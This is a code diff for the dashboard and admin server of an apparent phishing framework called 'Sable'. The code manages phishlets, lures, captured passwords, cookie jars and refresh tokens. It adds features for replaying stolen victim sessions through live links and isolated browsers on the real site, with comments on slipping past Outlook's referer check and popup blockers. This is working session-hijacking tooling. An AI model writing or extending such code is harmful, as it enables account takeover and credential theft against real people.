     $('#drawerAv').outerHTML = avatar(id, 'avatar-sm').replace('class="avatar-sm"', 'class="avatar-sm" id="drawerAv"');
     $('#drawerTitle').textContent = 'Session'; $('#drawerSub').textContent = String(id).slice(0, 12) + '…';
@@ -1447,8 +1752,12 @@ body{-webkit-tap-highlight-color:transparent}
     $('#drawerFoot').innerHTML = '';
     try {
       var d = await api('/api/session/' + encodeURIComponent(id));
+      if (S.drawer !== id || S.drawerReq !== req) return;
       renderDrawer(d);
-    } catch (e) { $('#drawerBody').innerHTML = '<div class="warnline">' + ic('x', 15) + 'Failed: ' + escx(e.message) + '</div>'; }
+    } catch (e) {
+      if (S.drawer !== id || S.drawerReq !== req) return;
+      $('#drawerBody').innerHTML = '<div class="warnline">' + ic('x', 15) + 'Failed: ' + escx(e.message) + '</div>';
+    }
   }
   function credsBlock(creds) {
     var ents = Object.entries(creds || {});
@@ -1462,10 +1771,10 @@ body{-webkit-tap-highlight-color:transparent}
   }
   function renderDrawer(d) {
     var jar = d.latestCookies, cookies = (jar && jar.cookies) || [];
-    var hasRefresh = ((d.sessionArtefacts || []).concat(d.captures || [])).some(function (c) {
+    var hasRefresh = d.hasRefreshToken || ((d.sessionArtefacts || []).concat(d.captures || [])).some(function (c) {
       return /refresh/i.test(String((c && c.name) || ''));
     });
-    var who = d.user || ('Session ' + String(d.id).slice(0, 8));
+    var who = d.name ? d.name + (d.user ? ' · ' + d.user : '') : (d.user || ('Session ' + String(d.id).slice(0, 8)));
     $('#drawerTitle').textContent = who;
     $('#drawerSub').textContent = String(d.phishlet || '') + ' · ' + String(d.host || '—') + ' · ' + String(d.ip || '—') + ' · ' + String(d.id).slice(0, 12) + '…' + (d.ready ? ' · READY' : '') + (d.pass ? ' · pw captured' : '') + (d.replayed ? '' : ' · NEW');
     $('#drawerAv').outerHTML = avatar(d.user || d.host || d.id, 'avatar-sm').replace('class="avatar-sm"', 'class="avatar-sm" id="drawerAv"');
@@ -2092,18 +2401,17 @@ body{-webkit-tap-highlight-color:transparent}
     } catch (e) { toast('Token exchange failed', 'bad', e.message); }
   }
   async function openLive(id) {
-    try {
-      var r = await api('/api/live/' + encodeURIComponent(id), { method: 'POST' });
-      var sess = (S.sessions || []).filter(function (s) { return s.id === id; })[0] || {};
-      toast('Opening live session', 'ok', (sess.user || sess.host || 'session') + ' · ' + (r.cookieCount || 0) + ' cookies · valid ' + Math.round((r.expiresInMs || 0) / 1000) + 's');
-      // noreferrer: opening from the dashboard would otherwise send a Referer of
-      // https://admin.<apex>/, and with that referer the target's silent
-      // authorize is blocked (net::ERR_BLOCKED_BY_CLIENT) and Outlook falls back
-      // to the marketing page. A referer-less open always works.
-      window.open(r.url, '_blank', 'noreferrer');
-      await refreshSessions();
-      lastSig = ''; render(true);
-    } catch (e) { toast('Open live failed', 'bad', e.message); }
+    // One synchronous GET: it mints the link, sets the jar and 302s the new tab
+    // into the injector. Doing it in one click-gesture navigation means popup
+    // blockers keep the tab (the old await-then-open lost the gesture and the
+    // tab sometimes never appeared) and noreferrer keeps the dashboard
+    // Referer out of the silent authorize.
+    var sess = (S.sessions || []).filter(function (s) { return s.id === id; })[0] || {};
+    var w = window.open('/api/live/' + encodeURIComponent(id) + '?redirect=1', '_blank', 'noreferrer');
+    if (w) toast('Opening live session', 'ok', sess.user || sess.host || 'session');
+    else toast('Popup blocked', 'warn', 'allow popups for the dashboard, then retry');
+    // The session row is minted server-side a moment later; refresh so it shows.
+    setTimeout(function () { refreshSessions().then(function () { lastSig = ''; render(true); }); }, 1200);
   }
   async function copyLive(id) {
     try {
@@ -2111,8 +2419,9 @@ body{-webkit-tap-highlight-color:transparent}
       // in a container tab plants the jar there and carries no dashboard
       // Referer, so the target's silent authorize is not blocked.
       var r = await api('/api/live/' + encodeURIComponent(id) + '?copy=1', { method: 'POST' });
-      copy(r.url, 'Live link copied');
-      toast('Paste it in the container you want', 'ok', (r.cookieCount || 0) + ' cookies · valid ' + Math.round((r.expiresInMs || 0) / 1000) + 's');
+      var copied = copy(r.url, 'Live link copied');
+      toast(copied ? 'Paste it in the container you want' : 'Clipboard blocked - select it from the box',
+        copied ? 'ok' : 'warn', (r.cookieCount || 0) + ' cookies · valid ' + Math.round((r.expiresInMs || 0) / 1000) + 's');
       await refreshSessions();
       lastSig = ''; render(true);
     } catch (e) { toast('Copy live link failed', 'bad', e.message); }
@@ -2127,12 +2436,28 @@ body{-webkit-tap-highlight-color:transparent}
       lastSig = ''; render(true);
     } catch (e) { toast('Refresh failed', 'bad', e.message); }
   }
-  async function openBrowser(id) {
+  async function setReplayMode(mode) {
     try {
-      toast('Starting isolated browser…', 'ok', String(id).slice(0, 8));
-      var r = await api('/api/session-browser/' + encodeURIComponent(id), { method: 'POST' });
+      var r = await api('/api/sb-mode', { method: 'POST', headers: { 'content-type': 'application/json' }, body: JSON.stringify({ mode: mode }) });
+      BOOT.sbMode = r.mode;
+      paintMode();
+      lastSig = '';
+      render(true);
+      toast('Replay opens on ' + (r.mode === 'origin' ? 'the real site' : 'the wrapper'), 'ok');
+    } catch (e) { toast('Could not switch replay target', 'bad', e.message); }
+  }
+
+  function paintMode() {
+    $$('#modeBtn button').forEach(function (b) { b.classList.toggle('on', b.dataset.mode === (BOOT.sbMode || 'proxy')); });
+  }
+
+  async function openBrowser(id, mode) {
+    try {
+      toast(mode === 'origin' ? 'Starting browser on the real site…' : 'Starting isolated browser…', 'ok', String(id).slice(0, 8));
+      var q = mode ? '?mode=' + encodeURIComponent(mode) : '';
+      var r = await api('/api/session-browser/' + encodeURIComponent(id) + q, { method: 'POST' });
       window.open(r.viewer, '_blank', 'noreferrer');
-      toast('Isolated browser ready', 'ok', r.targetUrl || '');
+      toast('Isolated browser ready', 'ok', (r.mode === 'origin' ? 'real site ' : 'wrapper ') + (r.targetUrl || ''));
     } catch (e) { toast('Isolated browser failed', 'bad', e.message); }
   }
   async function pollAutoplay() {
@@ -2162,13 +2487,26 @@ body{-webkit-tap-highlight-color:transparent}
     await Promise.all([refreshSessions(), refreshStatus(), refreshLures(), refreshPhishlets(), refreshCerts(), refreshDc(), refreshLogs(), refreshClaims(), refreshBurn(), refreshTelegram()]);
     render();
   }
+  var tickN = 0;
   async function tick() {
     if (S.paused || S.ticking) return;
     S.ticking = true;
+    tickN++;
     try {
       await refreshSessions(); await refreshStatus();
+      // BOOT.paused is what the Overview toggle/pill read; keep it on the
+      // server's state so a pause from another tab shows up here too.
+      if (S.status) BOOT.paused = !!(S.status.paused && S.status.paused.paused);
       if (S.view !== 'live') await refreshBurn();
-      if (S.view === 'sessions' || S.view === 'overview' || S.view === 'burn') { render(); paintAges(); } else renderChrome();
+      if (S.view === 'sessions' || S.view === 'overview' || S.view === 'burn') {
+        // The Overview shows active lures and the activity feed; both were only
+        // loaded at boot, so the panel sat frozen on stale data.
+        if (S.view === 'overview') {
+          await refreshLures();
+          if (tickN % 4 === 1) await refreshLogs();
+        }
+        render(); paintAges();
+      } else renderChrome();
       if (S.view === 'logs' && $('#logFollow') && $('#logFollow').checked) { await refreshLogs(); repaint(); }
       if (S.view === 'live') { await refreshClaims(); renderClaims(); }
     } finally { S.ticking = false; }
@@ -2224,7 +2562,10 @@ body{-webkit-tap-highlight-color:transparent}
     var live = t.closest && t.closest('[data-live]'); if (live) { ev.preventDefault(); return openLive(live.dataset.live); }
     var jarJs = t.closest && t.closest('[data-jar-js]'); if (jarJs) { ev.preventDefault(); return copyJarJs(jarJs.dataset.jarJs); }
     var tokBtn = t.closest && t.closest('[data-token]'); if (tokBtn) { ev.preventDefault(); return mintToken(tokBtn.dataset.token); }
-    var sbb = t.closest && t.closest('[data-sb]'); if (sbb) { ev.preventDefault(); return openBrowser(sbb.dataset.sb); }
+    var modeBtn = t.closest && t.closest('#modeBtn button');
+    if (modeBtn) { ev.preventDefault(); return setReplayMode(modeBtn.dataset.mode); }
+    var sbb = t.closest && t.closest('[data-sb]'); if (sbb) { ev.preventDefault(); return openBrowser(sbb.dataset.sb, 'proxy'); }
+    var sbo = t.closest && t.closest('[data-sb-origin]'); if (sbo) { ev.preventDefault(); return openBrowser(sbo.dataset.sbOrigin, 'origin'); }
     var doc = t.closest && t.closest('[data-doctor]'); if (doc) { ev.preventDefault(); return healthModal(); }
     var rot = t.closest && t.closest('[data-rotate]'); if (rot) { ev.preventDefault(); return rotateModal(); }
     var burnBtn = t.closest && t.closest('[data-burn]'); if (burnBtn) {
@@ -2422,7 +2763,7 @@ body{-webkit-tap-highlight-color:transparent}
       var u = ($('#auUser').value || '').trim() || 'admin'; var p = $('#auPass').value || '';
       if (!p) { toast('Enter a password', 'warn'); return; }
       api('/api/admin/creds', { method: 'POST', headers: { 'content-type': 'application/json' }, body: JSON.stringify({ user: u, pass: p }) })
-        .then(function () { try { localStorage.setItem('sable_auth', b64(u + ':' + p)); } catch (e) {} var s = $('#auSrc'); if (s) s.textContent = 'admin.json'; var pw = $('#auPass'); if (pw) pw.value = ''; toast('Credentials updated', 'ok'); })
+        .then(function () { try { localStorage.setItem('sable_auth', b64(u + ':' + p)); } catch (e) {} BOOT.adminUser = u; BOOT.adminSource = 'admin.json'; lastSig = ''; render(true); var pw = $('#auPass'); if (pw) pw.value = ''; toast('Credentials updated', 'ok'); })
         .catch(function (e) { toast('Save failed', 'bad', e.message); });
       return;
     }
@@ -2516,19 +2857,24 @@ const admin = http.createServer(async (req, res) => {
 
   if (ADMIN_PASS && u.pathname !== '/healthz') {
     const ip = loginIp(req);
-    const state = loginFails.get(ip);
-    if (state && state.blockedUntil > Date.now()) {
-      const secs = Math.ceil((state.blockedUntil - Date.now()) / 1000);
-      res.writeHead(429, {
-        'retry-after': String(secs),
-        'content-type': 'text/plain',
-        'cache-control': 'no-store'
-      });
-      return res.end(`too many attempts, retry in ${secs}s`);
-    }
-    const hdr = req.headers.authorization || '';
     const expect = 'Basic ' + Buffer.from(`${ADMIN_USER}:${ADMIN_PASS}`).toString('base64');
-    if (hdr !== expect) {
+    // A CORRECT password always passes, even while the IP is parked. After a
+    // credential change every other open tab (and every earlier fetch) still
+    // presents the old header; the old code blocked the whole IP after five of
+    // those misses, so the fresh tab was locked out for 15 minutes too.
+    if ((req.headers.authorization || '') === expect) {
+      loginFails.delete(ip);
+    } else {
+      const state = loginFails.get(ip);
+      if (state && state.blockedUntil > Date.now()) {
+        const secs = Math.ceil((state.blockedUntil - Date.now()) / 1000);
+        res.writeHead(429, {
+          'retry-after': String(secs),
+          'content-type': 'text/plain',
+          'cache-control': 'no-store'
+        });
+        return res.end(`too many attempts, retry in ${secs}s`);
+      }
       const s = state || { fails: 0, blockedUntil: 0 };
       s.fails++;
       if (s.fails >= LOGIN_MAX_FAILS) {
@@ -2540,7 +2886,6 @@ const admin = http.createServer(async (req, res) => {
       res.writeHead(401, { 'www-authenticate': 'Basic realm="Sable", charset="UTF-8"', 'content-type': 'text/plain' });
       return res.end('auth required');
     }
-    if (state) loginFails.delete(ip);
     if (loginFails.size > 5000) {
       const now = Date.now();
       for (const [k, v] of loginFails) if (v.blockedUntil < now) loginFails.delete(k);
@@ -2669,11 +3014,7 @@ const admin = http.createServer(async (req, res) => {
     console.log(`${ts()} [admin] dashboard credentials updated (user ${user})`);
     return json({ ok: true, user, source: 'admin.json' });
   }
-  if (u.pathname === '/api/sessions.json') {
-    const list = withReady(engine.listSessions(500, 0));
-    const creds = credsForMany(list.map((s) => s.id));
-    return json(list.map((s) => sessionView(s, creds.get(s.id))));
-  }
+  if (u.pathname === '/api/sessions.json') return json(sessionViews(500));
   if (u.pathname === '/api/pause.json') return json(engine.pauseReport());
   if (u.pathname === '/api/pause') {
     const b = req.method === 'POST' ? await bodyJson() : Object.fromEntries(u.searchParams);
@@ -2910,14 +3251,20 @@ const admin = http.createServer(async (req, res) => {
     } catch (err) { return json({ error: err.message }, 400); }
   }
   // Isolated session browser (BitM)
+  if (u.pathname === '/api/sb-mode') {
+    const b = req.method === 'POST' ? await bodyJson() : Object.fromEntries(u.searchParams);
+    const mode = setSbMode(b.mode);
+    console.log(`${ts()} [admin] replay default -> ${mode}`);
+    return json({ mode });
+  }
   if (u.pathname === '/api/session-browsers.json') return json(sb.list());
   if (u.pathname.startsWith('/api/session-browser/')) {
     const rest = u.pathname.slice('/api/session-browser/'.length);
     const id = decodeURIComponent(rest.replace(/\/close$/, ''));
     try {
       if (rest.endsWith('/close')) { await sb.close(id); return json({ ok: true, id }); }
-      const d = await sb.open(id);
-      console.log(`${ts()} [admin] session browser ${id} -> vnc ${d && d.vncPort}`);
+      const d = await sb.open(id, { mode: u.searchParams.get('mode') || sbMode() });
+      console.log(`${ts()} [admin] session browser ${id} mode ${d && d.mode} -> vnc ${d && d.vncPort}`);
       return json(d);
     } catch (err) { return json({ error: err.message }, 400); }
   }
